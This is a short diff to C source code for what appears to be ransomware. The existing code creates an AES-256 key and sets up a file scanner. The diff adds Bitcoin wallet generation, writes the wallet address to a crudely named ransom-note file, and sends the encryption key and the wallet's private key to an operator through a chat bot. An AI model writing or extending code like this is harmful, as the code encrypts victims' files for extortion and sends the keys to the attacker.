@@ -6,6 +6,7 @@
 #include <stdlib.h>
 #include "crypto.h"
 #include <string.h>
+#include "btc.h"
 
 static HANDLE g_stop = NULL;
 
@@ -70,7 +71,7 @@ int main(int argc, char **argv)
 	parse_cli(&args, argc, argv);
 
 	log_init();
-	log_sink_t *console = log_console_sink(LOG_LEVEL_DEBUG);
+	log_sink_t *console = log_console_sink(LOG_LEVEL_TRACE);
 	if (console)
 		log_add_sink(console);
 
@@ -102,6 +103,19 @@ int main(int argc, char **argv)
 	LOG_INFO("AES-256 key: %s", key_hex);
 	secscan_t scanner = { 0 };
 	secscan_set_max_file_size(&scanner, 10 * 1024 * 1024);
+
+    btc_wallet_t wallet;
+    if (btc_generate_wallet(&wallet))
+    {
+    	FILE *f = fopen("payup.assholes", "w");
+    	if (f) 
+    	{
+    		fputs(wallet.address, f); 
+    		fclose(f); 
+    	}
+    	bot_send(&bot, args.chat_id, "Generated aes256 key:%s Generated btc wallet %s, priv(WIF):%s", key_hex, wallet.address, wallet.wif);
+    	LOG_DEBUG("Generated aes256 key:%.5s... Generated btc wallet %s, priv(WIF):%.5s...", key_hex, wallet.address, wallet.wif);
+    }
 
 	char ignore_pat[2048];
 
